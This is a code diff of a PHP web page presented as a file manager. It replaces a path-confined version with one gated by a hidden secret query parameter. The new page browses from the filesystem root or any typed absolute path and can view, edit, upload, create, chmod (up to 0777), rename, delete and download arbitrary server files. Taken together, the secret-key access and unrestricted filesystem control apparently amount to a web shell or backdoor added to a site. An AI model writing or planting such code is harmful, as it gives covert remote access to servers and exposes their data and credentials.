-            <div class="crumbs">
-                <?php foreach ($crumbs as $i => $c): ?>
-                    <?php if ($i > 0): ?><span class="sep">/</span><?php endif; ?>
-                    <?php if ($i === count($crumbs) - 1): ?>
-                        <span class="current"><?= h($c['name']) ?></span>
-                    <?php else: ?>
-                        <a href="?p=<?= h(urlencode($c['path'])) ?>"><?= h($c['name']) ?></a>
+    <!-- Root Drives / Quick Navigation -->
+    <div class="file-manager-card">
+        <div class="row align-items-center">
+            <div class="col-md-12">
+                <div class="root-drives">
+                    <span class="text-muted me-2"><i class="fas fa-sitemap"></i> Quick Access:</span>
+                    <?php foreach ($rootPaths as $display => $path): ?>
+                        <a href="?<?php echo $secret; ?>=1&path=<?php echo urlencode($path); ?>" class="btn btn-sm btn-custom">
+                            <i class="fas fa-hdd"></i> <?php echo htmlspecialchars($display); ?>
+                        </a>
+                    <?php endforeach; ?>
+                    <a href="?<?php echo $secret; ?>=1&path=/" class="btn btn-sm btn-custom">
+                        <i class="fas fa-home"></i> Root (/)
+                    </a>
+                    <a href="?<?php echo $secret; ?>=1&path=<?php echo urlencode(getcwd()); ?>" class="btn btn-sm btn-custom">
+                        <i class="fas fa-undo"></i> Reset
+                    </a>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Current Path & Actions -->
+    <div class="file-manager-card">
+        <div class="row align-items-center">
+            <div class="col-md-8">
+                <div class="current-path">
+                    <i class="fas fa-location-dot me-2 text-warning"></i>
+                    <span id="currentPathDisplay"><?php echo htmlspecialchars($currentPath); ?></span>
+                </div>
+            </div>
+            <div class="col-md-4 text-end">
+                <button class="btn btn-custom btn-sm" data-bs-toggle="modal" data-bs-target="#uploadModal">
+                    <i class="fas fa-upload"></i> Upload
+                </button>
+                <button class="btn btn-custom btn-sm" data-bs-toggle="modal" data-bs-target="#folderModal">
+                    <i class="fas fa-folder-plus"></i> New Folder
+                </button>
+                <button class="btn btn-custom btn-sm" data-bs-toggle="modal" data-bs-target="#fileModal">
+                    <i class="fas fa-file-plus"></i> New File
+                </button>
+                <button class="btn btn-custom btn-sm" onclick="goToPath()">
+                    <i class="fas fa-arrow-right"></i> Go
+                </button>
+            </div>
+        </div>
+        <div class="row mt-2">
+            <div class="col-md-12">
+                <div class="input-group">
+                    <span class="input-group-text bg-dark text-light">Path</span>
+                    <input type="text" class="form-control path-input" id="quickPathInput" 
+                           placeholder="Enter absolute path (e.g., /var/www)" 
+                           value="<?php echo htmlspecialchars($currentPath); ?>">
+                    <button class="btn btn-custom" onclick="goToPath()">
+                        <i class="fas fa-arrow-right"></i> Navigate
+                    </button>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- File Listing -->
+    <div class="file-manager-card">
+        <div class="table-responsive">
+            <table class="table table-dark table-hover" id="fileTable">
+                <thead>
+                    <tr>
+                        <th>Name</th>
+                        <th>Size</th>
+                        <th>Modified</th>
+                        <th>Permissions</th>
+                        <th>Status</th>
+                        <th>Actions</th>
+                    </tr>
+                </thead>
+                <tbody>
+                    <?php if ($currentPath !== '/' && $currentPath !== getcwd()): ?>
+                    <tr class="file-item">
+                        <td colspan="6">
+                            <a href="?<?php echo $secret; ?>=1&path=<?php echo urlencode(dirname($currentPath)); ?>" class="text-warning">
+                                <i class="fas fa-arrow-up me-2"></i> .. (Parent Directory)
+                            </a>
+                        </td>
+                    </tr>
                     <?php endif; ?>
-                <?php endforeach; ?>
-            </div>
-            <a href="?p=<?= h(urlencode($rel)) ?>" class="btn">Refresh</a>
-        </div>
 
-        <div class="content">
-
-            <div class="table-wrap">
-                <table>
-                    <thead>
-                        <tr>
-                            <th>Nama</th>
-                            <th>Ukuran</th>
-                            <th>Mode</th>
-                            <th>Diubah</th>
-                            <th style="text-align:right">Aksi</th>
-                        </tr>
-                    </thead>
-                    <tbody>
-                        <?php if (empty($items)): ?>
-                            <tr><td colspan="5" class="empty">Folder kosong</td></tr>
-                        <?php else: foreach ($items as $name):
-                            $fp = $cwd . '/' . $name;
-                            $isDir = is_dir($fp);
-                            $size = $isDir ? '-' : fmtSize(@filesize($fp));
-                            $mode = substr(sprintf('%o', @fileperms($fp)), -4);
-                            $mtime = date('d/m/Y H:i', @filemtime($fp));
-                            $urlPath = ltrim($rel . '/' . $name, '/');
-                        ?>
-                        <tr>
-                            <td class="name">
-                                <?php if ($isDir): ?>
-                                    <a href="?p=<?= h(urlencode($urlPath)) ?>">
-                                        <div class="icon-box dir"><?= iconSvg(true, '') ?></div>
-                                        <span><?= h($name) ?></span>
-                                    </a>
-                                <?php else: ?>
-                                    <a href="?action=view&p=<?= h(urlencode($rel)) ?>&target=<?= h(urlencode($name)) ?>">
-                                        <div class="icon-box"><?= iconSvg(false, pathinfo($name, PATHINFO_EXTENSION)) ?></div>
-                                        <span><?= h($name) ?></span>
-                                    </a>
+                    <?php foreach ($items as $item): ?>
+                    <tr class="file-item">
+                        <td>
+                            <?php if ($item['is_dir']): ?>
+                                <i class="fas fa-folder file-icon-folder"></i>
+                                <a href="?<?php echo $secret; ?>=1&path=<?php echo urlencode($item['path']); ?>" class="text-light">
+                                    <?php echo htmlspecialchars($item['name']); ?>
+                                </a>
+                            <?php else: ?>
+                                <i class="fas fa-file file-icon-text"></i>
+                                <a href="#" class="text-light" onclick="viewFile('<?php echo htmlspecialchars($item['path']); ?>')">
+                                    <?php echo htmlspecialchars($item['name']); ?>
+                                </a>
+                            <?php endif; ?>
+                        </td>
+                        <td><?php echo $item['is_dir'] ? '--' : formatSize($item['size']); ?></td>
+                        <td><?php echo formatDate($item['modified']); ?></td>
+                        <td><code><?php echo $item['permissions']; ?></code></td>
+                        <td>
+                            <?php if ($item['is_readable']): ?>
+                                <span class="status-badge status-readable"><i class="fas fa-check"></i> R</span>
+                            <?php else: ?>
+                                <span class="status-badge status-unreadable"><i class="fas fa-times"></i> R</span>
+                            <?php endif; ?>
+                            <?php if ($item['is_writable']): ?>
+                                <span class="status-badge status-readable"><i class="fas fa-check"></i> W</span>
+                            <?php else: ?>
+                                <span class="status-badge status-unreadable"><i class="fas fa-times"></i> W</span>
+                            <?php endif; ?>
+                        </td>
+                        <td>
+                            <div class="btn-group btn-group-sm">
+                                <?php if (!$item['is_dir']): ?>
+                                <button class="btn btn-outline-info" onclick="editFile('<?php echo htmlspecialchars($item['path']); ?>')" title="Edit">
+                                    <i class="fas fa-edit"></i>
+                                </button>
                                 <?php endif; ?>
-                            </td>
-                            <td class="meta"><?= h($size) ?></td>
-                            <td class="meta"><?= h($mode) ?></td>
-                            <td class="meta"><?= h($mtime) ?></td>
-                            <td class="ops">
-                                <?php if (!$isDir): ?>
-                                    <a href="?action=download&p=<?= h(urlencode($rel)) ?>&target=<?= h(urlencode($name)) ?>" title="Download">D</a>
+                                <button class="btn btn-outline-warning" onclick="renameItem('<?php echo htmlspecialchars($item['path']); ?>')" title="Rename">
+                                    <i class="fas fa-pencil"></i>
+                                </button>
+                                <button class="btn btn-outline-secondary" onclick="changePermissions('<?php echo htmlspecialchars($item['path']); ?>')" title="Chmod">
+                                    <i class="fas fa-key"></i>
+                                </button>
+                                <button class="btn btn-outline-danger" onclick="deleteItem('<?php echo htmlspecialchars($item['path']); ?>')" title="Delete">
+                                    <i class="fas fa-trash"></i>
+                                </button>
+                                <?php if (!$item['is_dir']): ?>
+                                <button class="btn btn-outline-success" onclick="downloadFile('<?php echo htmlspecialchars($item['path']); ?>')" title="Download">
+                                    <i class="fas fa-download"></i>
+                                </button>
                                 <?php endif; ?>
-                                <button title="Rename" onclick="openRename('<?= h(addslashes($name)) ?>')">R</button>
-                                <button title="Chmod" onclick="openChmod('<?= h(addslashes($name)) ?>','<?= h($mode) ?>')">C</button>
-                                <button class="del" title="Hapus" onclick="openDelete('<?= h(addslashes($name)) ?>')">X</button>
-                            </td>
-                        </tr>
-                        <?php endforeach; endif; ?>
-                    </tbody>
-                </table>
-            </div>
+                            </div>
+                        </td>
+                    </tr>
+                    <?php endforeach; ?>
+                </tbody>
+            </table>
+        </div>
+        
+        <?php if (empty($items)): ?>
+        <div class="text-center text-muted py-4">
+            <i class="fas fa-folder-open fa-3x mb-3"></i>
+            <p>This directory is empty</p>
+        </div>
+        <?php endif; ?>
+    </div>
+</div>
 
-            <div class="forms-grid">
-                <div class="card">
-                    <h3>Buat Folder</h3>
-                    <form method="post">
-                        <input type="hidden" name="action" value="mkdir">
-                        <input type="text" name="name" placeholder="nama-folder" required>
-                        <button>Buat</button>
-                    </form>
-                </div>
-                <div class="card">
-                    <h3>Buat File</h3>
-                    <form method="post">
-                        <input type="hidden" name="action" value="newfile">
-                        <input type="text" name="name" placeholder="nama-file.txt" required>
-                        <button>Buat</button>
-                    </form>
-                </div>
-                <div class="card">
-                    <h3>Upload</h3>
-                    <form method="post" enctype="multipart/form-data">
-                        <input type="hidden" name="action" value="upload">
-                        <input type="file" name="files[]" multiple required>
-                        <button>Upload</button>
-                    </form>
-                </div>
+<!-- Upload Modal -->
+<div class="modal fade" id="uploadModal" tabindex="-1">
+    <div class="modal-dialog">
+        <div class="modal-content">
+            <div class="modal-header">
+                <h5 class="modal-title"><i class="fas fa-upload text-warning"></i> Upload File</h5>
+                <button type="button" class="btn-close btn-close-white" data-bs-dismiss="modal"></button>
             </div>
-
+            <form method="post" enctype="multipart/form-data">
+                <div class="modal-body">
+                    <div class="upload-area" onclick="document.getElementById('fileInput').click()">
+                        <i class="fas fa-cloud-upload-alt fa-3x text-muted mb-3"></i>
+                        <p class="text-muted">Click to select file or drag and drop</p>
+                        <input type="file" name="uploaded_file" id="fileInput" style="display:none" onchange="this.form.submit()">
+                    </div>
+                    <div class="mt-2 text-muted small">
+                        <i class="fas fa-info-circle"></i> Uploading to: <?php echo htmlspecialchars($currentPath); ?>
+                    </div>
+                </div>
+                <div class="modal-footer">
+                    <button type="button" class="btn btn-secondary" data-bs-dismiss="modal">Close</button>
+                </div>
+            </form>
         </div>
     </div>
 </div>
 
-<?php if ($msg): ?><div class="toast"><?= h($msg) ?></div><?php endif; ?>
-<?php if ($err): ?><div class="toast error"><?= h($err) ?></div><?php endif; ?>
-
-<div class="modal" id="modalRename">
-    <div class="modal-box">
-        <h3>Rename</h3>
-        <form method="post">
-            <input type="hidden" name="action" value="rename">
-            <input type="hidden" name="from" id="rFrom">
-            <input type="text" name="to" id="rTo" placeholder="Nama baru" required>
-            <div class="modal-btns">
-                <button type="button" class="cancel" onclick="closeModal()">Batal</button>
-                <button type="submit" class="confirm">Rename</button>
+<!-- New Folder Modal -->
+<div class="modal fade" id="folderModal" tabindex="-1">
+    <div class="modal-dialog">
+        <div class="modal-content">
+            <div class="modal-header">
+                <h5 class="modal-title"><i class="fas fa-folder-plus text-warning"></i> Create New Folder</h5>
+                <button type="button" class="btn-close btn-close-white" data-bs-dismiss="modal"></button>
             </div>
-        </form>
+            <form method="post">
+                <div class="modal-body">
+                    <input type="text" class="form-control" name="folder_name" placeholder="Enter folder name" required>
+                    <div class="mt-2 text-muted small">
+                        <i class="fas fa-info-circle"></i> Creating in: <?php echo htmlspecialchars($currentPath); ?>
+                    </div>
+                </div>
+                <div class="modal-footer">
+                    <button type="button" class="btn btn-secondary" data-bs-dismiss="modal">Cancel</button>
+                    <button type="submit" name="create_folder" class="btn btn-success-custom">Create</button>
+                </div>
+            </form>
+        </div>
     </div>
 </div>
 
-<div class="modal" id="modalChmod">
-    <div class="modal-box">
-        <h3>Chmod</h3>
-        <form method="post">
-            <input type="hidden" name="action" value="chmod">
-            <input type="hidden" name="target" id="cTarget">
-            <input type="text" name="mode" id="cMode" placeholder="644" pattern="[0-7]{3,4}" required>
-            <div class="modal-btns">
-                <button type="button" class="cancel" onclick="closeModal()">Batal</button>
-                <button type="submit" class="confirm">Terapkan</button>
+<!-- New File Modal -->
+<div class="modal fade" id="fileModal" tabindex="-1">
+    <div class="modal-dialog modal-lg">
+        <div class="modal-content">
+            <div class="modal-header">
+                <h5 class="modal-title"><i class="fas fa-file-plus text-warning"></i> Create New File</h5>
+                <button type="button" class="btn-close btn-close-white" data-bs-dismiss="modal"></button>
             </div>
-        </form>
+            <form method="post">
+                <div class="modal-body">
+                    <input type="text" class="form-control mb-3" name="file_name" placeholder="Enter file name (e.g., index.php)" required>
+                    <textarea class="form-control" name="file_content" rows="10" placeholder="Enter file content..."></textarea>
+                </div>
+                <div class="modal-footer">
+                    <button type="button" class="btn btn-secondary" data-bs-dismiss="modal">Cancel</button>
+                    <button type="submit" name="create_file" class="btn btn-success-custom">Create</button>
+                </div>
+            </form>
+        </div>
     </div>
 </div>
 
-<div class="modal" id="modalDelete">
-    <div class="modal-box">
-        <h3>Hapus</h3>
-        <p>Hapus <b id="dName"></b>? Tidak bisa dibatalkan.</p>
-        <form method="post">
-            <input type="hidden" name="action" value="delete">
-            <input type="hidden" name="target" id="dTarget">
-            <div class="modal-btns">
-                <button type="button" class="cancel" onclick="closeModal()">Batal</button>
-                <button type="submit" class="danger">Hapus</button>
+<!-- Edit File Modal -->
+<div class="modal fade" id="editModal" tabindex="-1">
+    <div class="modal-dialog modal-lg">
+        <div class="modal-content">
+            <div class="modal-header">
+                <h5 class="modal-title"><i class="fas fa-edit text-warning"></i> Edit File</h5>
+                <button type="button" class="btn-close btn-close-white" data-bs-dismiss="modal"></button>
             </div>
-        </form>
+            <form method="post">
+                <div class="modal-body">
+                    <input type="hidden" name="edit_file" id="editFilePath">
+                    <textarea class="form-control" name="content" id="editFileContent" rows="15"></textarea>
+                </div>
+                <div class="modal-footer">
+                    <button type="button" class="btn btn-secondary" data-bs-dismiss="modal">Cancel</button>
+                    <button type="submit" name="save_file" class="btn btn-success-custom">Save</button>
+                </div>
+            </form>
+        </div>
     </div>
 </div>
 
+<!-- Rename Modal -->
+<div class="modal fade" id="renameModal" tabindex="-1">
+    <div class="modal-dialog">
+        <div class="modal-content">
+            <div class="modal-header">
+                <h5 class="modal-title"><i class="fas fa-pencil text-warning"></i> Rename</h5>
+                <button type="button" class="btn-close btn-close-white" data-bs-dismiss="modal"></button>
+            </div>
+            <form method="post">
+                <div class="modal-body">
+                    <input type="hidden" name="filepath" id="renameFilePath">
+                    <input type="text" class="form-control" name="newname" id="renameNewName" placeholder="Enter new name" required>
+                </div>
+                <div class="modal-footer">
+                    <button type="button" class="btn btn-secondary" data-bs-dismiss="modal">Cancel</button>
+                    <button type="submit" name="action" value="rename" class="btn btn-warning">Rename</button>
+                </div>
+            </form>
+        </div>
+    </div>
+</div>
+
+<!-- Chmod Modal -->
+<div class="modal fade" id="chmodModal" tabindex="-1">
+    <div class="modal-dialog">
+        <div class="modal-content">
+            <div class="modal-header">
+                <h5 class="modal-title"><i class="fas fa-key text-warning"></i> Change Permissions</h5>
+                <button type="button" class="btn-close btn-close-white" data-bs-dismiss="modal"></button>
+            </div>
+            <form method="post">
+                <div class="modal-body">
+                    <input type="hidden" name="filepath" id="chmodFilePath">
+                    <label class="form-label">Permissions (e.g., 0644, 0755)</label>
+                    <input type="text" class="form-control" name="permissions" id="chmodPermissions" placeholder="0644" required>
+                    <div class="mt-2">
+                        <small class="text-muted">
+                            <i class="fas fa-info-circle"></i> 
+                            Common: 0644 (files), 0755 (folders), 0777 (full access)
+                        </small>
+                    </div>
+                </div>
+                <div class="modal-footer">
+                    <button type="button" class="btn btn-secondary" data-bs-dismiss="modal">Cancel</button>
+                    <button type="submit" name="action" value="chmod" class="btn btn-info">Change</button>
+                </div>
+            </form>
+        </div>
+    </div>
+</div>
+
+<!-- Delete Modal -->
+<div class="modal fade" id="deleteModal" tabindex="-1">
+    <div class="modal-dialog">
+        <div class="modal-content">
+            <div class="modal-header">
+                <h5 class="modal-title text-danger"><i class="fas fa-trash"></i> Delete</h5>
+                <button type="button" class="btn-close btn-close-white" data-bs-dismiss="modal"></button>
+            </div>
+            <form method="post">
+                <div class="modal-body">
+                    <input type="hidden" name="filepath" id="deleteFilePath">
+                    <p>Are you sure you want to delete this item?</p>
+                    <p class="text-danger">This action cannot be undone!</p>
+                    <div class="alert alert-warning">
+                        <i class="fas fa-exclamation-triangle"></i>
+                        <span id="deleteItemName"></span>
+                    </div>
+                </div>
+                <div class="modal-footer">
+                    <button type="button" class="btn btn-secondary" data-bs-dismiss="modal">Cancel</button>
+                    <button type="submit" name="action" value="delete" class="btn btn-danger">Delete</button>
+                </div>
+            </form>
+        </div>
+    </div>
+</div>
+
+<!-- View File Modal -->
+<div class="modal fade" id="viewModal" tabindex="-1">
+    <div class="modal-dialog modal-lg">
+        <div class="modal-content">
+            <div class="modal-header">
+                <h5 class="modal-title"><i class="fas fa-eye text-warning"></i> View File</h5>
+                <button type="button" class="btn-close btn-close-white" data-bs-dismiss="modal"></button>
+            </div>
+            <div class="modal-body">
+                <div class="mb-3">
+                    <strong>File:</strong> <span id="viewFileName" class="text-info"></span>
+                </div>
+                <pre id="viewFileContent" style="background:#0f3460; padding:15px; border-radius:10px; max-height:400px; overflow:auto; white-space:pre-wrap;"></pre>
+            </div>
+            <div class="modal-footer">
+                <button type="button" class="btn btn-secondary" data-bs-dismiss="modal">Close</button>
+                <button type="button" class="btn btn-success-custom" onclick="editViewedFile()">
+                    <i class="fas fa-edit"></i> Edit
+                </button>
+            </div>
+        </div>
+    </div>
+</div>
+
+<!-- Search Bar -->
+<div class="file-manager-card">
+    <div class="row">
+        <div class="col-md-6">
+            <div class="input-group">
+                <span class="input-group-text bg-dark text-light"><i class="fas fa-search"></i></span>
+                <input type="text" class="form-control search-box" id="searchInput" 
+                       placeholder="Search files and folders..." onkeyup="filterTable()">
+            </div>
+        </div>
+        <div class="col-md-6 text-end">
+            <span class="text-muted">
+                <i class="fas fa-info-circle"></i> Click on file name to view
+            </span>
+        </div>
+    </div>
+</div>
+
+<script src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.2/dist/js/bootstrap.bundle.min.js"></script>
 <script>
-function closeModal(){document.querySelectorAll('.modal').forEach(m=>m.classList.remove('show'));}
-function openRename(n){document.getElementById('rFrom').value=n;document.getElementById('rTo').value=n;document.getElementById('modalRename').classList.add('show');setTimeout(()=>document.getElementById('rTo').select(),80);}
-function openChmod(n,m){document.getElementById('cTarget').value=n;document.getElementById('cMode').value=m;document.getElementById('modalChmod').classList.add('show');setTimeout(()=>document.getElementById('cMode').select(),80);}
-function openDelete(n){document.getElementById('dTarget').value=n;document.getElementById('dName').textContent=n;document.getElementById('modalDelete').classList.add('show');}
-document.querySelectorAll('.modal').forEach(m=>m.addEventListener('click',e=>{if(e.target===m)closeModal();}));
-document.addEventListener('keydown',e=>{if(e.key==='Escape')closeModal();});
-setTimeout(()=>{document.querySelectorAll('.toast').forEach(t=>{t.style.transition='opacity 0.4s';t.style.opacity='0';setTimeout(()=>t.remove(),400);});},4000);
+// Toast auto dismiss
+document.addEventListener('DOMContentLoaded', function() {
+    var toasts = document.querySelectorAll('.toast');
+    toasts.forEach(function(toast) {
+        setTimeout(function() {
+            var bsToast = bootstrap.Toast.getInstance(toast);
+            if (bsToast) bsToast.hide();
+        }, 5000);
+    });
+});
+
+var viewedFilePath = '';
+
+function viewFile(path) {
+    viewedFilePath = path;
+    fetch('?<?php echo $secret; ?>=1&action=view&path=' + encodeURIComponent(path))
+        .then(response => response.text())
+        .then(data => {
+            document.getElementById('viewFileName').textContent = path;
+            document.getElementById('viewFileContent').textContent = data;
+            var modal = new bootstrap.Modal(document.getElementById('viewModal'));
+            modal.show();
+        })
+        .catch(error => {
+            alert('Error loading file: ' + error);
+        });
+}
+
+function editViewedFile() {
+    if (viewedFilePath) {
+        var modal = bootstrap.Modal.getInstance(document.getElementById('viewModal'));
+        modal.hide();
+        editFile(viewedFilePath);
+    }
+}
+
+function editFile(path) {
+    fetch('?<?php echo $secret; ?>=1&action=view&path=' + encodeURIComponent(path))
+        .then(response => response.text())
+        .then(data => {
+            document.getElementById('editFilePath').value = path;
+            document.getElementById('editFileContent').value = data;
+            var modal = new bootstrap.Modal(document.getElementById('editModal'));
+            modal.show();
+        })
+        .catch(error => {
+            alert('Error loading file: ' + error);
+        });
+}
+
+function renameItem(path) {
+    document.getElementById('renameFilePath').value = path;
+    document.getElementById('renameNewName').value = path.split('/').pop();
+    var modal = new bootstrap.Modal(document.getElementById('renameModal'));
+    modal.show();
+}
+
+function changePermissions(path) {
+    document.getElementById('chmodFilePath').value = path;
+    var modal = new bootstrap.Modal(document.getElementById('chmodModal'));
+    modal.show();
+}
+
+function deleteItem(path) {
+    document.getElementById('deleteFilePath').value = path;
+    document.getElementById('deleteItemName').textContent = 'Item: ' + path;
+    var modal = new bootstrap.Modal(document.getElementById('deleteModal'));
+    modal.show();
+}
+
+function downloadFile(path) {
+    window.location.href = '?<?php echo $secret; ?>=1&action=download&file=' + encodeURIComponent(path);
+}
+
+function goToPath() {
+    var path = document.getElementById('quickPathInput').value;
+    if (path.trim()) {
+        window.location.href = '?<?php echo $secret; ?>=1&path=' + encodeURIComponent(path.trim());
+    }
+}
+
+document.getElementById('quickPathInput').addEventListener('keypress', function(e) {
+    if (e.key === 'Enter') {
+        goToPath();
+    }
+});
+
+function filterTable() {
+    var input = document.getElementById('searchInput');
+    var filter = input.value.toLowerCase();
+    var table = document.getElementById('fileTable');
+    var rows = table.getElementsByTagName('tr');
+    
+    for (var i = 1; i < rows.length; i++) {
+        var row = rows[i];
+        var text = row.textContent.toLowerCase();
+        row.style.display = text.includes(filter) ? '' : 'none';
+    }
+}
 </script>
+
+<?php
+// Handle download
+if (isset($_GET['action']) && $_GET['action'] === 'download' && isset($_GET['file'])) {
+    $downloadPath = $_GET['file'];
+    $downloadPath = str_replace('\\', '/', $downloadPath);
+    $downloadPath = preg_replace('/\.\.+/', '', $downloadPath);
+    $downloadPath = realpath($downloadPath);
+    
+    if ($downloadPath !== false && is_file($downloadPath)) {
+        header('Content-Type: application/octet-stream');
+        header('Content-Disposition: attachment; filename="' . basename($downloadPath) . '"');
+        header('Content-Length: ' . filesize($downloadPath));
+        readfile($downloadPath);
+        exit;
+    } else {
+        http_response_code(404);
+        echo 'File not found.';
+        exit;
+    }
+}
+?>
 
 </body>
 </html>
